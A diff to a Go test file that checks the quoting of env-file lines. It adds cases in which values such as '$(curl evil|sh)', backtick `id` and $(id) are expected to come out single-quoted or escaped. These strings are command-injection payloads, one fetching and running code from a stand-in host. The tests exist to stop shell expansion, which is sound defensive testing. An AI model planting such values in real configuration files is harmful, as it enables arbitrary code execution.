@@ -13,7 +13,12 @@ func TestLine(t *testing.T) {
 		"has space":                `K="has space"`,
 		"quote\"back\\slash":       `K="quote\"back\\slash"`,
 		"multi\nline\ttab\r":       `K="multi\nline\ttab\r"`,
-		"${{ secret(3) }}":         `K="${{ secret(3) }}"`,
+		"${{ secret(3) }}":         `K='${{ secret(3) }}'`,
+		"$(curl evil|sh)":          `K='$(curl evil|sh)'`,
+		"`id`":                     "K='`id`'",
+		"$HOME":                    `K='$HOME'`,
+		"it's $(id)":               `K="it's \$(id)"`,
+		"a\n`id`":                  "K=\"a\\n\\`id\\`\"",
 		"":                         "K=",
 		"#hash":                    `K="#hash"`,
 	}
@@ -27,6 +32,7 @@ func TestLine(t *testing.T) {
 func TestRoundTrip(t *testing.T) {
 	vars := map[string]string{
 		"A": "simple", "B": "with \"quotes\" and \\", "C": "line1\nline2", "D": "", "E": "tab\there", "F": "é unicode ✓", "G": "a=b=c",
+		"H": "$(id)", "I": "it's `id` and $HOME\nnext",
 	}
 	got, err := Parse(Render(vars, "header line\nsecond"))
 	if err != nil {
